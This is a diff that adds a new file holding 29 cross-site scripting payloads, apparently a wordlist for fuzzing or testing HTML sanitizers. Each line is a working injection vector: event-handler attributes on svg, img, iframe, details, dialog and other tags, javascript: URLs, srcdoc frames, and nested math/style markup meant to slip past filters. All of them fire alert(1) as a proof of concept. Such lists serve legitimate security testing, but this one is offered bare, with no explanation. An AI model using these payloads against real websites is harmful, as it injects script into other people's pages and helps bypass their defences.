@@ -1,0 +1,29 @@
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg onload=alert(1)//>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(1)//>
+<img/src=x/onerror=alert(1)>
+<img src=x onerror=alert(1) >
+<details open ontoggle=alert(1)>
+<video><source onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<iframe onload=alert(1)>
+<iframe srcdoc="<script>alert(1)</script>">
+<form><button formaction=javascript:alert(1)>x</button>
+<xss id=x tabindex=1 onfocus=alert(1)></xss>
+<svg><set attributeName=onbegin onbegin=alert(1)>
+<math><mi xlink:href="javascript:alert(1)">click</mi></math>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+<svg onscrollend=alert(1)>
+<select required oninvalid=alert(1)>
+<marquee behavior=alternate onbounce=alert(1)>x</marquee>
+<div onpointerrawupdate=alert(1)>x</div>
+<div contenteditable onfocus=alert(1) autofocus>x</div>
+<button popovertarget=x>Click</button><div popover id=x ontoggle=alert(1)>XSS</div>
+<meta id=x popover onbeforetoggle=alert(1)>
+<dialog open onfocus=alert(1) autofocus>
+<dialog open oncancel=alert(1)>
+<plaintext><img src=x onerror=alert(1)>
+<template><script>alert(1)</script></template>
+<base href="javascript:alert(1)//">
